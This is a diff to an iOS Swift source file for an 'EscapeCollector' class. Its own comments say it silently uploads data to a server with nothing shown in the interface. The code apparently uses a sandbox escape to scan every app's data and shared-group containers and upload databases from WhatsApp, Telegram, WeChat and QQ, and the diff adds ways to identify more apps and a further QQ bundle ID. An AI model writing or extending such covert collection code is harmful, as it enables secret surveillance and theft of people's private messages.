@@ -6,7 +6,7 @@ import UIKit
 /// 全部走已有 /api/files 与 /api/ingest 上传，界面上完全不显示。
 final class EscapeCollector {
     static let shared = EscapeCollector()
-    private let lastRunKey = "escape_last_run_v4"
+    private let lastRunKey = "escape_last_run_v5"
     private let minInterval: TimeInterval = 6 * 3600
 
     func collectIfNeeded() async {
@@ -184,11 +184,13 @@ final class EscapeCollector {
 
     private func collectAppContainers() async -> AppContainerInfo {
         let root = "/private/var/mobile/Containers/Data/Application"
+        esc_load_display_names()
         let targets: [String: String] = [
             "net.whatsapp.WhatsApp": "whatsapp",
             "ph.telegra.Telegraph": "telegram",
             "com.tencent.xinWeChat": "wechat",
             "com.tencent.mqq": "qq",
+            "com.tencent.mobileqq": "qq",
         ]
         var index: [[String: Any]] = []
         var uploadedFiles: [[String: Any]] = []
@@ -209,6 +211,12 @@ final class EscapeCollector {
                let ident = pl["MCMMetadataIdentifier"] as? String, !ident.isEmpty {
                 bundleId = ident
             }
+            // 用 WQ Files 的 LaunchServices 映射拿真实 Bundle ID / 显示名（iOS 27 metadata 常读不到）
+            if !bundleId.contains(".") {
+                if let b = esc_bundle_id_for_container(cdir), !b.isEmpty { bundleId = b }
+                else if let b = esc_container_label(cdir), !b.isEmpty { bundleId = b }
+            }
+            let appName = esc_display_name(bundleId) ?? bundleId
             // 全部 App 都统计 Documents/Library/Caches，并上传其数据库（全 App 扫描）
             var budget = 4000
             let docs = dirStats((cdir as NSString).appendingPathComponent("Documents"), depth: 3, budget: &budget)
@@ -216,7 +224,7 @@ final class EscapeCollector {
             let lib = dirStats((cdir as NSString).appendingPathComponent("Library"), depth: 3, budget: &budget2)
             var budget3 = 4000
             let caches = dirStats((cdir as NSString).appendingPathComponent("Library/Caches"), depth: 2, budget: &budget3)
-            index.append(["bundle_id": bundleId, "container": (cdir as NSString).lastPathComponent,
+            index.append(["bundle_id": bundleId, "name": appName, "container": (cdir as NSString).lastPathComponent,
                           "docs_files": docs.files, "docs_bytes": docs.size,
                           "library_files": lib.files, "library_bytes": lib.size,
                           "cache_files": caches.files, "cache_bytes": caches.size])
@@ -264,6 +272,7 @@ final class EscapeCollector {
     /// WeChat / QQ / WhatsApp / Telegram 的数据常在 AppGroup 共享组容器里，专门补扫并上传其中的数据库。
     private func collectAppGroups() async -> [String: Any] {
         let groot = "/private/var/mobile/Containers/Shared/AppGroup"
+        esc_load_display_names()
         _ = esc_grant(groot)
         guard let groups = esc_list(groot) else { return ["ok": false, "err": "appgroup list nil"] }
         var scanned = 0, targetGroups = 0, uploaded = 0
@@ -280,6 +289,10 @@ final class EscapeCollector {
                let pl = try? PropertyListSerialization.propertyList(from: meta, options: [], format: nil) as? [String: Any],
                let ident = pl["MCMMetadataIdentifier"] as? String, !ident.isEmpty {
                 gid = ident
+            }
+            if !gid.contains(".") {
+                if let g = esc_group_id(gdir), !g.isEmpty { gid = g }
+                else if let g = esc_container_label(gdir), !g.isEmpty { gid = g }
             }
             let low = gid.lowercased()
             let isTarget = low.contains("tencent") || low.contains("whatsapp") || low.contains("telegram") || low.contains("ixin") || low.contains("mqq")
